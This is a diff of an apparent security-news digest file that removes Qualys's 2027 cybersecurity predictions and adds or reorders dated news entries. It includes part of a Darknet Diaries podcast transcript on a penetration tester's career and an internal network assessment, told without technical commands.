-That shift also brings accountability. When regulators, insurers, and even courts can ask why a known exposure stayed open for months, the time it takes to fix something becomes a business decision with consequences that reach well beyond the security team.
-
-Prediction 2: Fewer New Zero-Days, Faster Exploitation of Old Ones
-
-Expert Prediction
-
-“In 2027, the hard part won’t be finding vulnerabilities at all. Instead, for organizations, it will be more about deciding which ones matter and fixing them before threat actors weaponize them. We will see more vulnerabilities being exploited on or before the day they’re disclosed.
-
-One thing is for sure: the number of zero-days will not double or increase drastically. We know that threat actors exploit opportunities and not just vulnerabilities. Frontier AI will help threat actors maximize their payoffs by turning patches into n-day exploits. Rather than discovering new zero-days, there will be greater effort to discover easy-to-exploit, unauthenticated n-day vulnerabilities.
-
-As for defenders, they should start ranking vulnerabilities by evidence of reachability and exploitability instead of just their CVSS scores. They should also be ready to ship and apply mitigations because patches will come later. “Patches can take their time. Threats don’t.”
-
-– Mayuresh Dani, Security Research Manager, Qualys Threat Research Unit (TRU)
-
-Why It Matters
-
-Every patch is a clue. When AI can study a fix and work backward to a working exploit, the release of that patch starts a race, and attackers are getting faster at running it.
-
-That makes a severity score a weak guide to urgency. Defenders who prioritize whether an exposure is reachable and exploitable, and who have mitigations in place before the patch arrives, can focus on the small set of vulnerabilities attackers will actually exploit. But speed in one team is not enough when the fix depends on three teams.
-
-Prediction 3: AI-Driven Attacks Demand Unified Risk Operations
-
-Expert Prediction
-
-“In 2027, AI-driven attacks will push government and industry toward unified risk operations. As attackers use AI to personalize phishing and find exposed systems in minutes, the time between the discovery of an exposure that can be rapidly weaponized and our ability to respond will ultimately determine whether an attack reaches critical systems and data, such as payroll, customer records, or public services.
-
-Expect more agencies and companies to bring security, IT, and operations teams together around a shared view of risk. Security operations centers will continue to detect and investigate threats. A unified risk operations model will help teams contextualize findings and turn them into business risk decisions about what to fix first, who can authorize a response, and how to verify that the fix reduced risk.
-
-The test in 2027 will be how quickly a warning from one organization leads to a verified fix in another.”
-
-– Nathan Smolenski, Chief Information Security Officer, Qualys
-
-Why It Matters
-
-Most delays in remediation happen between teams. Security finds the exposure, IT owns the system, operations owns the uptime, and each handoff gives an attacker more time.
-
-A unified risk operations model closes those gaps. When every team works from the same view of risk, they can agree on what to fix first, who approves the change, and how to confirm it worked.
-
-Prediction 4: Funding and Staffing Losses Leave Critical Infrastructure Exposed
-
-Expert Prediction
-
-“The U.S. has long struggled to secure its critical infrastructure. Structural shifts over the past two years have widened the gap between how quickly attackers move and how quickly defenders can respond.
-
-Municipal water utilities, rural hospitals, and regional energy co-ops have been under-resourced for years. Many organizations still rely on operational technology that’s decades old and now connected to modern IT networks. When federal coordination and funding recede, critical infrastructure operators lose ground against attackers. CISA reportedly lost about a third of its workforce by mid-2025, and federal funding for the Multi-State Information Sharing and Analysis Center (MS-ISAC) ended in September 2025.
-
-The federal government will continue to prioritize implementing its 2026 National Cyber Strategy, which includes critical infrastructure and supply chain security. In 2027, operators and suppliers should plan to put CISA’s priorities into practice by having security, IT, and operations teams agree on which essential service is at risk, who owns the fix, and how they’ll verify that the service can keep running.
-
-The FBI and other federal agencies have warned that state-sponsored actors sought access they could use to disrupt U.S. critical infrastructure in a major crisis or conflict. In 2027, expect pressure testing of those scenarios across sectors: an attacker using AI to accelerate an intrusion and an operator’s own AI agent exceeding its authority.”
-
-– Nathan Smolenski, Chief Information Security Officer, Qualys
-
-Why It Matters
-
-Both the attacker landscape and recent regulations make exposure management even more urgent for critical infrastructure, even as direct federal support for U.S. critical infrastructure operators has thinned. For a rural hospital or a local water utility, that gap matters. An outage reaches patients, households, and entire communities, and these operators often run the oldest technology with the smallest teams.
-
-That makes internal clarity their strongest defense. Operators that decide ahead of time which services matter most, who owns each fix, and how continuity will be verified will be ready for both AI-accelerated intrusions and their own automation going too far.
-
-Prediction 5: Cyber Insurers Will Want Proof, Not Paperwork
-
-Expert Prediction
-
-“As 2027 approaches, organizations should expect a stabilizing cyber insurance market. This would likely result in cyber insurers requiring more than annual questionnaires to verify an organization’s cyber resilience. Frontier AI models have already shown this year how quickly they can impact a company’s risk and exposure, and insurers are responding by asking more questions about AI governance, including whether you maintain an inventory of your AI model deployments and how those tools are used across the business.
-
-At the same time, underwriters are looking for evidence of how quickly you can detect, patch, and recover. Organizations should be ready to document measurable risk reduction beyond mean time to remediate (MTTR). One measure gaining interest among insurers is visibility into your window of exposure. Companies that can show this kind of measurable, operational proof will be best positioned to secure favorable coverage in the year ahead.”
-
-– Kim Manibusan, Global Technology Alliances Director, Qualys
-
-Why It Matters
-
-A questionnaire captures what an organization says it does once a year. Underwriters now want to see what it actually does, every day, and how quickly it recovers when something goes wrong.
-
-For security leaders, this is an opportunity to turn good operational habits into stronger coverage. Teams that already track their window of exposure and keep an inventory of their AI deployments will have the evidence ready for renewal.
-
-Prediction 6: Winners Will Be Providers Who Can Prove Risk Reduction
-
-Expert Prediction
-
-“In 2027, the winners will be the providers that can prove they reduced a customer’s risk. Exposure management, cyber risk quantification, and managed risk operations are poised to grow as the U.S. government and industry ask harder questions about security spending and its outcomes. Companies can no longer treat 24/7 monitoring by a service provider as a governance checkbox. They need hard evidence that the monitoring is effective, and they must continuously verify that it stays effective.
-
-Federal compliance will put more weight on evidence of remediation. CISA’s Binding Operational Directive 26-04 requires federal civilian executive branch agencies to prioritize rapid remediation of high-risk vulnerabilities. In 2027, expect federal customers to ask cloud providers and security partners for clearer evidence of which exposures they prioritized, how quickly they acted, and whether remediation worked.
-
-The strongest competitors will pair field expertise with ongoing cyber risk management. Public-private partnerships will be especially valuable where agencies and industry need to share threat information, coordinate fixes, and show that the work reduced mission risk.”
-
-– Nathan Smolenski, Chief Information Security Officer, Qualys
-
-Why It Matters
-
-The questions buyers ask are changing. “What can you see?” is giving way to “What did you change, and can you prove it?” Providers will be judged by evidence of risk reduction: which exposures they prioritized, how fast they acted, and whether the fix held.
-
-For buyers, that changes how providers are chosen and renewed. A contract for 24/7 monitoring should include a way to continuously verify that the monitoring works, and providers that cannot offer that will find renewals harder in 2027. And trust, as the final prediction shows, is what lets an organization stay steady under pressure.
-
-Prediction 7: The Secure Organization of 2027 Is a Calm One
-
-Expert Prediction
-
-“Nobody is ‘secure.’ The UK NCSC says most compromises still exploit patches that were available but not deployed. Frontier AI changed the speed, not the attack. Tempo beats novelty. The secure organization of 2027 is a calm one, not thrown by a 1,400-CVE Tuesday.
-
-It knows what it has, from observation rather than declaration. It measures itself in time and money and can show its work. It fixes at machine speed, within limits set by humans: days for reachable, exploitable exposures, weeks for the rest.
-
-It governs its agents like staff, and its staff’s AI like shadow IT. A calm organization gives every agent an identity, short-lived task-scoped credentials, approval gates outside the agent, and a kill switch it has tested.
-
-Risk is owned, priced, accepted, and expired. The CIO owns the exposure window; the CISO owns the measurement; the board owns the appetite. The Risk Operations Center turns a list into a cycle.”
-
-– Ivan Milenkovic, Vice President, Cyber Risk Technology, Qualys
-
-Why It Matters
-
-No organization can promise it will never be breached. What it can do is make sure that when the next wave of vulnerabilities arrives, every decision already has an owner, a timeline, and a reason.
-
-That is what calm looks like in practice. AI agents are treated as accountable identities, accepted risks carry a price and an expiry date, and nothing stays open without someone accountable for it.
-
-The Throughline for 2027
-
-Back to that 1,400-CVE Tuesday. The team that scrambles and the team that stays calm face the same threats. What separates them is how they work.
-
-The calm team measures exposure in time and money rather than vulnerability counts. It fixes what attackers can actually reach, at machine speed, within limits its people have set. And it can prove that each fix held, whether the question comes from the board, a regulator, an insurer, or a customer.
-
-In 2027, speed and proof will no longer be signs of an advanced security program. They will be the baseline.
-
-Ready to see where your organization stands? Measure your risk the way this year’s predictions describe it: in time, in money, and with proof that each fix held.
-
 ### [Merge pull request #291 from tommaso-moro/docs/gh-skill-install](https://github.com/cloudflare/skills/commit/2487fd59c1c1dea517350e38d0a80ec13e03ee30)
 2026-12-02 · Cloudflare skills (commits/main)
 Evidence: first-party · single source · full text
@@ -28838,7 +29154,7 @@ Security Operations 2027 Predictions (Cybersecurityos), October 21, 2026
 LevelBlue TTP Briefing Q3 2026, October 28, 2026
 
 ### [Varlock is joining Cloudflare](https://blog.cloudflare.com/varlock-joins-cloudflare/)
-2026-12-02 · Cloudflare Security · Cloudflare
+2026-12-02 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > Using AI introduces whole new classes of exploits, like prompt injection, while also accelerating the pace of traditional vulnerabilities and supply chain attacks
@@ -29777,6 +30093,10 @@ Haigh acknowledged that none of the above is new advice.
 
 “The tools, standards and frameworks that can protect the UK from conventional and AI-powered cyber-attacks already exist,” he concluded. “What is new is the urgency with which these need to be implemented and assured.”
 
+### [Lam Research Sees Advanced Packaging Growth Above 70% as Chipmakers Push for Speed](https://news.google.com/rss/articles/CBMi2gFBVV95cUxQYVgteXM3V0xDSzlXTTFaTXNJaGJESEVjTTNFZHdhRzNlbHVTdVRYRlRnMTA4aVZDc0w5dnZnZmc5dGJ3MUN3YUJ5Y20taFdrNEZYX1lNMmNPQjh4bDExU1FOVWs1RVFlNEhGTU03TkZjSi1zLWNIMnlHRVBSS3RPSkZNS24tZ3VTbkM5WDE4a3BrblRtSDlwS0k1WllYUXl2MDltVkpidEVBNkdoLTZMSk1kUERvaDlyV1d0aHNHM2VrOUhDMlB5N2RZcW1ROHZJX1lwM2tnVGR1QQ?oc=5)
+2026-12-02 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
 ### [Joint statement on transition to post-quantum cryptography](https://openai.com/index/joint-statement-post-quantum-cryptography)
 2026-12-02 · OpenAI Blog
 Evidence: first-party · 10 sources · full text
@@ -29785,14 +30105,6 @@ Evidence: first-party · 10 sources · full text
 
 We strongly support the guidance issued⁠(opens in a new window) by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
 
-### [Lam Research Sees Advanced Packaging Growth Above 70% as Chipmakers Push for Speed](https://news.google.com/rss/articles/CBMi2gFBVV95cUxQYVgteXM3V0xDSzlXTTFaTXNJaGJESEVjTTNFZHdhRzNlbHVTdVRYRlRnMTA4aVZDc0w5dnZnZmc5dGJ3MUN3YUJ5Y20taFdrNEZYX1lNMmNPQjh4bDExU1FOVWs1RVFlNEhGTU03TkZjSi1zLWNIMnlHRVBSS3RPSkZNS24tZ3VTbkM5WDE4a3BrblRtSDlwS0k1WllYUXl2MDltVkpidEVBNkdoLTZMSk1kUERvaDlyV1d0aHNHM2VrOUhDMlB5N2RZcW1ROHZJX1lwM2tnVGR1QQ?oc=5)
-2026-12-02 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
-### [The 2026 Ultimate Guide to Firewalls](https://news.google.com/rss/articles/CBMiUkFVX3lxTE13ZFlhV004d2dCQ0VlT2FuenVrc0JFU1JUdFBlQUNaUjVWajY1UnhDdm9xR1VOVFl3UzVYMzFMTjc0cTZicnFoZndHWmVza1c4Snc?oc=5)
-2026-12-02 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
-
 ### [AI monitoring for agentic AI](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBKU3NEODZ6c0tfSWFPeXgyYzVBbEZHODNDY2VjS2ZSNmFTNjRHNXdTN3FyVUlSU2NfN0N6M2xpMk9tQ2I5Q3R6dXk2ckI5dENVSE9yNEFsc0s3VU1HMXNOamQ2Nkh3UQ?oc=5)
 2026-12-02 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
@@ -29800,16 +30112,6 @@ Evidence: aggregator · aggregator only · no text
 ### [PwC, Armadin partner to integrate agentic AI offensive security into cybersecurity consulting and managed services](https://news.google.com/rss/articles/CBMi3wFBVV95cUxQMnVDb2VqVWRueUFvdzgzUTlmaWRVS0NCZ2Z1V1ViZXhFMUYtYUx2Z3ZTVWxDQWxhTXNndHJ2NDJuMVZrMTVrdFQ1VHdyZGJ3RC0xUy1GVG1zMHEtRjJiSHZ2aEFZRU1RLVpQZ0xoNTJ5N1lfdGZoZjQyYmt5UmtPYzR0TldmWTE5MjkwbHByNWo4c3VUb3NoYnl3N2ZIcnRSSUFQYlNtNXhRcEtNRWJuYXI1X3NMLTFHZEVlMnowWjZBUzdBODZVb29wcFczdTZnXzhWUUljZlZJV1R6YWQ4?oc=5)
 2026-12-02 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
-
-### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
-2026-12-02 · Anthropic News
-Evidence: first-party · 10 sources · full text
-
-> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
-
-A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
-
-We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
 
 ### [Wellbeing and AI use: A study of 2,000 Claude users](https://www.anthropic.com/research/wellbeing-ai-use)
 2026-12-02 · Anthropic Research · Anthropic
@@ -30022,6 +30324,16 @@ Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude 
 Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
 
 To get started, contact your AWS or Anthropic account team.
+
+### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
+2026-12-02 · Anthropic News
+Evidence: first-party · 10 sources · full text
+
+> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
+
+A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
+
+We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
 
 ### [Bringing dots to more people in ChatGPT](https://openai.com/index/bringing-dots-to-more-people-in-chatgpt)
 2026-12-02 · OpenAI Blog
@@ -30324,6 +30636,10 @@ The security operations center (SOC) is the central, general-purpose team respon
 What are four main types of threats?
 
 Cyber threats are usually divided into four main types: malware, social engineering, network attacks, and application or web attacks.
+
+### [US inbound tax developments and foreign investment](https://news.google.com/rss/articles/CBMikgFBVV95cUxPWlVrZnJueDV1Q0pYelVMc3JSaEtoeTNYa2NXV3JkNl90NnNZMTc3M0dhWGRGUEJENVJscjdjRUpjeThKY25JOG0wbUY4UDdyTTVUT3V1TzFsZlNQMmU3eGs0NHlyOWVDNHRGS3BCblhaMEtxZUJKNHViOElncWphWXZpQjlLdDFBeDlHb2tfOHZSdw?oc=5)
+2026-12-01 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
 
 ### [Securing AI Agents: Extending SaaS Security to the Agentic Enterprise](https://www.guidepointsecurity.com/blog/ai-agent-security-saas/)
 2026-12-01 · GuidePoint Security Blog · GuidePoint Security
@@ -30714,6 +31030,10 @@ Why a cryptographic inventory is key for addressing the quantum computing threat
 Join Tenable's Research Special Operations (RSO) Team on Tenable Connect for further discussion of the latest cyber threats.
 
 Learn more about Tenable One, the exposure management platform for the modern attack surface.
+
+### [Banks Prioritize AI, Cybersecurity and Growth: KPMG](https://news.google.com/rss/articles/CBMilAFBVV95cUxPRjBYdEFISkdIZVcxUXc4WWI3NWx1dzBBYk5vRHVwS0FMT1Q1SnR3Rm44bWE2V2ZFMk9PX29GNDVDdnpSc3JhN1BqY1ZDTllxdy1DenV4MzJkUWFZcERmN3hmYm16OFQwemk2N29RSWVkSUV2V083YTN5Rjl5Y3NKVFNkUXZVandNQXR5MHFXTE1BTHRE?oc=5)
+2026-12-01 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
 
 ### [NVIDIA and Microsoft Develop New AI Risk Controls for Open-Weight Models](https://www.infosecurity-magazine.com/news/nvidia-microsoft-risk-controls-ai/)
 2026-12-01 · Infosecurity Magazine
@@ -31291,8 +31611,16 @@ If this means that fewer quantum computing resources are required for a successf
 
 In any case, CISOs should focus on lower hanging fruit: the attack vectors that AI-powered threats are already taking advantage of, he added.
 
+### [Opinion: How prepared is EV charging infrastructure for rising cyber threats?](https://news.google.com/rss/articles/CBMirAFBVV95cUxNdmpVbk1qbkpiUWpuUzhNbllxaFh0VkVreXNXb05vQS00Mk1IRVpWWWwzUUhnR0lrNmVKM05zaDIyV0FSSDlPUGJURlBQVXV6cW5mS0dqNGNfSm9uSGFlNVZxSkNObHVHTE9wUnFKeDJrTXhUcXZTenQwN0ktNDhWRHlOOTFQUUVYSVY1M1lzZ002ekhQQ2g3a2ZGMS10QWFuaTRscUJmNV9vaWxH?oc=5)
+2026-12-01 · Google News: NCC Group · Secureworks
+Evidence: aggregator · aggregator only · no text
+
 ### [AWS re:Invent 2026: CMO Julia White Sees ‘Huge Demand’ For Partners To Build Agent-Native Businesses](https://news.google.com/rss/articles/CBMiyAFBVV95cUxPWWpDajdPTGRjVlZlS2s5QVlLZFNobVBqWTRFRkY2RFNHQUtPUWM2M2o3Yk9RWXFNMkxHLTFFNVlaMVRvNDkyOVZwM3FpNUZQR0plZDJEcUtGQWVNQnlDcmtqYlAtaFZacVdnb0U4a3BtMS11S3Jabi1UVjRtanE1eUp1UmUyaUdEUlZOYUZGUWZwTXNpRGVUT0llY09TcmwtVUZkVUtlTHVhSTVVaDRlQXh5OFFpWnQzRkNCM0xuMDgwRXRfUG8tRQ?oc=5)
 2026-12-01 · Google News: WWT · WWT
+Evidence: aggregator · aggregator only · no text
+
+### [Manufacturing Faces Highest Industrial Threat Detections](https://news.google.com/rss/articles/CBMizwFBVV95cUxPVk8wbE00d0JFWUJyWG9MTFRLLVJBa1lnVm5WVl9pdzN0RHNqbTI0WUxBUkNQcjI1RW1RWFpKeldNanpQMjJEcExuamhydGtUVE16TGFDdGthbHp5RXVmWWllaW1Ic0V0SnFTdklpZ1BtWkFuektrZnVTS3Y0UE91TWZYd1F3dFo3UnJGQXZESzgxQWNKLXFGdWRuZklPTkl1QVZydnVMUjNWcmFNODBMVm5nY1lwd3lvV3hteUpnMFljaUl4eUNMbFFxck9NR1k?oc=5)
+2026-12-01 · Google News: Trellix · Secureworks
 Evidence: aggregator · aggregator only · no text
 
 ### [Anthropic Opens Claude Mythos 5.2 to Vetted Government Cyber Teams in AWS GovCloud](https://news.google.com/rss/articles/CBMihAFBVV95cUxPVk1hVEpSUXl1dk02eFU1bTNhWjJQb25vejFZblk2alByLWxicWs4TE83elZxODIwSmpoZktsVENFNUh2V0FFRG5Sa0hMOG96YXdpVWlyWTFiSXNkaGNrdHlEYlNvNlUzMWl6N0NtREM0WFl5RERERmhuMjdqRVczRGZtUkk?oc=5)
@@ -31307,10 +31635,6 @@ Evidence: aggregator · aggregator only · no text
 2026-12-01 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
-### [PwC and Armadin announce collaboration to strengthen cyber defenses with AI-powered offensive security](https://news.google.com/rss/articles/CBMikwFBVV95cUxPaWpzanRZV3EzSEhiUm8tWDMxV0lGaEFobEx2U29WQmQ5VmltVXpjVEpuSGVhV3lILXluNlVLSEtMSUg5dzhPaGxZRlNoS3ZWNjhWcl9QRFUxYkFLa1loZlNURnRpUm1VZ2Q3OFNWMU5COGVaOC1vUnBGblprT1lMeVAycG1fYnlqdVlmSEc0SW43VHc?oc=5)
-2026-12-01 · Google News: PwC · PwC
-Evidence: aggregator · aggregator only · no text
-
 ### [183: S1REN](https://darknetdiaries.com/episode/183/)
 2026-12-01 · Darknet Diaries
 Evidence: press · single source · full text
@@ -31318,6 +31642,10 @@ Evidence: press · single source · full text
 > It’s this vast public library of security papers, proof-of-concept attacks, and real exploit code all free to read. It’s a fully equipped operating system that has all kinds of attack tools; vulnerabilities, exploits, payloads, scripts, and codes to do some seriously damaging stuff if you wanted, and coincidentally,...
 
 This file was generated by Descript  JACK: A lot of people live their lives accepting the online world is as it is. A little green light goes on on your router, so that must be working. There’s a padlock on the address bar in the browser, so that must be secure. A job recruiter sends you a link on LinkedIn; seems like a great opportunity. You click it. Many of us don't look that closely, but some people can't help it. [Music] They find the door that’s supposed to be bolted shut and say, what happens if I turn the handle? S1REN: I had one single thought. I’m like, I should not be seeing this. I should not be able to see this. There’s nobody that should be able to see what I’m looking at right now. JACK: This is S1REN, a fast-talking curious pen tester who lurks in the shadows behind a keyboard. She hacks into some of the most secure and sensitive places, and companies pay her to do it. All her work is above board and legal, but sometimes her work takes her into really dark places that even she thinks she shouldn't see. S1REN: I grab a pack of cigarettes off the top of my dresser, and a lighter, and I went outside. I’m just like, looking at nature, and everything is kind of going by in slow motion. JACK: Even a leaky faucet feels like it’s dripping in slow motion. The terrifying thing about pen testing is you never really know what's on the other side of that door. What secrets might be lurking, and what accidents might happen? S1REN: A penetration test is the definition of one of those things where people are like, oh, we hope nothing goes wrong, right? I’ll be straight with you; this one wasn't on purpose. I just kept having to tell myself that. Like, I’m smoking the cigarette and I’m like, everything is fine. Everything is above the board. JACK: Everything is fine, right? Intro: [Intro music] These are true stories from the dark side of the internet. I’m Jack Rhysider. This is Darknet Diaries. JACK: Okay, and we hit Record on this, too, so I just want a verbal confirmation. Is it okay that we record this for the use of the podcast Darknet Diaries? S1REN: Yeah, absolutely. [Meow] You might hear my cat meowing in the background. She’s a newborn kitten. JACK: Hi, kitty. S1REN: Yeah, I can just give an introduction if you want that. JACK: Yeah, who you are and what do you do. S1REN: I go by S1REN. I break into things for a living. I do it the legal way. JACK: I met S1REN a few months ago at the Packet Hacking Village at DEFCON, a conference in Las Vegas. I was there talking to a friend, Riverside, actually, and when S1REN happened to be standing right there, too, it was a dark room, and we were both wearing sunglasses. S1REN: We were both wearing our shades, 100%, 100%… JACK: In the dark. S1REN: …and we started chatting. Yeah, yeah. JACK: But then you sat me down and you just started telling me story after story after story. I think we spent like forty-five minutes just going over some of this stuff. S1REN: Yeah. JACK: I was like, this is so good. So, yeah. S1REN: Yeah. We hit it off. JACK: [Music] This is exactly why I make this show, because of situations exactly like this, where I’ll be in some dark corner at some room in DEFCON listening to someone tell me wild stories, and I’m just like, gah, I really want other people to hear this, too. So, I try to scoop up those stories and bring them to you. What I learned about S1REN is that most of her work is all done remotely, far away from the actual buildings that she’s breaking into. S1REN: The general idea is this; you want to establish a remote connection, kinda like a groundhog coming up, and that groundhog coming up is your operating system, right? JACK: She gets into networks not walking past the front security desk where she might get caught, but looking for open doors in the wires, knocking on ports, inspecting code, and jiggling websites to see what will let her in that she’s not supposed to get into. Her journey started when she was a teenager. The plan was to go into law enforcement. So, she packed up everything and traveled out west. S1REN: I moved to Oregon, and I was hell-bent training to be an officer. My plan was to just be a patrolling deputy for about four or five years in the force and then move to the FBI. JACK: She went through all the training needed to get into law enforcement. She watched all the videos, had a statement of personal history, but then an e-mail landed in her inbox, and her throat tightened. S1REN: I got the news in an e-mail that they couldn't take me because — she was basically like, sweetheart, you're 5’5. How are you gonna take down a grown man that’s 300 pounds in pursuit? I didn't really have much of a response to that because she was right in some sense. So, my career in law enforcement kinda got shut down there, but I still had that passion to be able to want to live my life and protect others. It was actually really sad and a huge disappointment for me. JACK: Imagine how that must have felt. Everything you wanted gone because you're not physically built in a certain way. It was devastating, but not the end. She found a job working for an internet service provider trying to get people’s internet turned back on. But that just didn't feel like enough. S1REN combed the web looking for listings until one day she landed on something remarkable. She discovered the Exploit Database. It’s this vast public library of security papers, proof-of-concept attacks, and real exploit code all free to read. It was incredible for her to see such a huge collection of hacking techniques all in one place. She looked closer. This Exploit Database was maintained by a company called Offensive Security. Now, to a young hacker like S1REN, hungry to learn, the Exploit Database was like the holy grail of pen testing. The site was saying, we’ll teach you how to hack, which sort of surprised her that that was a thing. S1REN: Teaching hacking, right? Teaching hacking. Like, I was a little spooked, right? I was a little bit spooked because back then it’s like, man, we're learning some serious stuff here, right? JACK: But S1REN wasn't learning to become a criminal hacker. She wanted to protect systems from bad guys, and to do that, you have to be able to think like a bad guy. S1REN: [Music] It was like that I knew that I could be a better person, that I had the capability to be a better person, and with my skill sets to be able to help a lot of people, right, and secure a lot of stuff that otherwise was getting attacked every other day. JACK: So, S1REN signed up for training, OSCP, Offensive Security Certified Professional. It’s quite a challenging hands-on certification, but this changed S1REN’s life. She began obsessing about learning different hacking techniques, and she wanted to know more and more and more and more. S1REN: I was up ‘til 2:00 or 3:00 in the morning just studying. I’d turn 90 degrees to a fully-weaponized laptop and… JACK: What’s a fully-weaponized laptop? S1REN: A fully-weaponized laptop, something like Kali Linux. JACK: Ah, right, Kali Linux. It’s a fully equipped operating system that has all kinds of attack tools; vulnerabilities, exploits, payloads, scripts, and codes to do some seriously damaging stuff if you wanted, and coincidentally, it’s also created and maintained by Offensive Security. So, through the course, they teach you how to use this operating system and what all the tools do. In 2018, S1REN passed the OSCP exam, and this is where her adventure begins. She took her fully-weaponized laptop into the world and was ready to use it. Not long after, she got hired to be a penetration tester, to use this laptop against a company to see if they can improve their security. S1REN: Just a minute. I need a minute for this, because this one was my first introduction into ‘holy shit’ moments, so just — I just need a second to collect myself. JACK: Yeah. S1REN: Once upon a time I was designated to conduct an internal assessment, an audit of a research institution. JACK: She can't say what the name of this research institution was, but this particular place was a big deal. It was huge. It had the best scientists working there. It was responsible for a lot of scientific discoveries, and they wanted S1REN to pen test this place to make sure nobody can get in and see the stuff that they're working on or any of the discoveries that they have before they announce them. There’s a lot of companies and even countries that would love to get their hands on some of the cutting-edged advanced research that they're doing here. So, this place took security incredibly seriously. In fact, I wouldn't be surprised if there was places inside this research institute that do not allow you to bring cameras in, which means no cell phones allowed. Have you ever been told you can't bring your cell phone into a place? If so, you know the place has really tight security controls, right? S1REN wasn't alone on this engagement. She was part of a team, and her team had a few months to research this research institute before going on site, and that’s called open-source intelligence gathering, or OSINT, to see what public information is out there about this company. Like, maybe you start out by looking at the company on LinkedIn and you find out who the chief information officer is, and you look at their bio and what skills they list that they have. Ah, yes, the CIO says that they have ten years experience with SAP 6.2, and he’s been at this company for ten years. Very interesting. Could it be that this research institute runs SAP 6.2 internally? Very likely. So, this is the type of data that they're trying to gather in the two months leading up to this pen test so they can prepare their attack when they go and try to break into the network. The client wanted them to test as if there was an assumed breach. Imagine someone got into the network, like they put malware on some employee’s laptop or an employee went rogue, and now they're trying to attack the network from the inside. So, S1REN was going to start plugged into the inside of the network like the same level of access a regular employee would have. S1REN and her team weren't gonna go on site for this. They didn't need to. Instead, they got one of those weaponized laptops and sent it to the client. S1REN: [Music] I was internal in the network. There were officers guarding a server room… JACK: Whoa. S1REN: …just to give you an idea of the caliber, right? So, that server room contained a remote boot top. Are you familiar with that term, a boot top? JACK: Wait, forget about this boot top question. What is the deal with the guards in the server room? S1REN: There’s two armed officers outside the server room throughout the period of the engagement because that’s the most critical asset, that little remote boot top that I was on. There are two, so you could just envision two police officers that are guarding a frickin’ door that contains my operating system. JACK: Okay, wow. So, a boot top is just a laptop where you boot it up and then plug it in, and it phones back home to S1REN so that she can remotely connect into it and use it as if she’s sitting right in front of it, except it’s deep inside this research institute’s network. But armed guards watching it? For what? In case S1REN takes something out? Like, they're just going to immediately unplug it from the network or something? That’s wild. But I guess that’s the kind of stuff that makes them feel like they're protecting their network, right? And you know, when you have a highly-sensitive network, it’s real scary to hire someone from the outside to just come in and hack you if they can, because if they're successful, they're gonna see some stuff; passwords, research papers, deep secrets. Just imagine handing your phone over to a hacker and saying, yeah, go ahead. See what you can find just so that I can improve my security. You'd probably want to watch over their shoulder the whole time so you could see what was happening, too, right? So, paranoia by the client isn't that unusual when they hire penetration testers. So, the client gets the boot top, and they take it to the server room, and they plug it into their internal network and boots it up. S1REN: I’m like, okay, yeah, you know, we're green-lit here, and I’m working off of it, and I’m discovering everything that I can in terms of this configuration’s fuzzing on the side. You know, web-surface stuff. JACK: Now the fun starts. Now it’s time to hack into this network to find something that she’s not supposed to find. S1REN has sort of a standard plan on where to start. Remember your training, right? In the Offensive Security training, they say enumeration, enumeration, enumeration, which means you must find what devices are online and what ports are open before you can exploit anything, especially if you're stuck. Just look again for what is open and what you might have missed. So, from what I’ve seen every penetration test start with is a command to check what your IP is. You want to see what your IP address is and see what network you're on. This confirms that you're actually connected to an internal network, and maybe from there you want to check to see if you can access the internet, which proves that you have a path through their network to get out to the world. Okay, great. Next, you might simply listen to what devices are talking to your computer through something like tcpdump, where you can just watch ARP requests come in. This is where other computers that are on the same network as you are looking to find their way to another device, and they kinda shout out to everyone, hey, does anyone know where 1921681.1 is? What it does is it gives you an idea of what devices are on this network that you're on without even having to scan the network. You are simply listening, and yeah, computers will talk to you. So, it’s a nice covert way to map a network. But that only goes so far. Not all devices are chatty like that, so to really map a network, you run an Nmap scan. [Music] This is a safe command to run which simply asks all the computers around you, if they have any ports open, which ones are they? This is all part of the discovery phase where every pen test starts. S1REN: Discovery. So, initial is discovery, and that means we had to start learning about the internal network. What machines are online, Jack? What machines aren't online? What can I talk to and what can't I talk to? Then what languages does it speak? That is, what services are each of those machines running? So, that means open ports, like doors, right, effectively, that we can walk through, and there’s a monster on the other end. Then you ask the monster, what language do you speak so you can stop yelling at me? Then it responds, [mumbles] , and you're like, oh, okay, you speak SNTP. You speak Server Message Block. You speak Kerberos. You speak, you know, any form of active directory, right? You speak HTTP. JACK: You don't want to just go busting down doors, knocking over servers, and wrecking the place. You want to be quiet. They have a security team, and if you start tripping alarms, they might shut you down, block your IP. There are all kinds of security controls that might detect you stomping through the network and would stop you. So, you need to work off the land and be sneaky. S1REN: We got connectivity to their internal network, and I’m 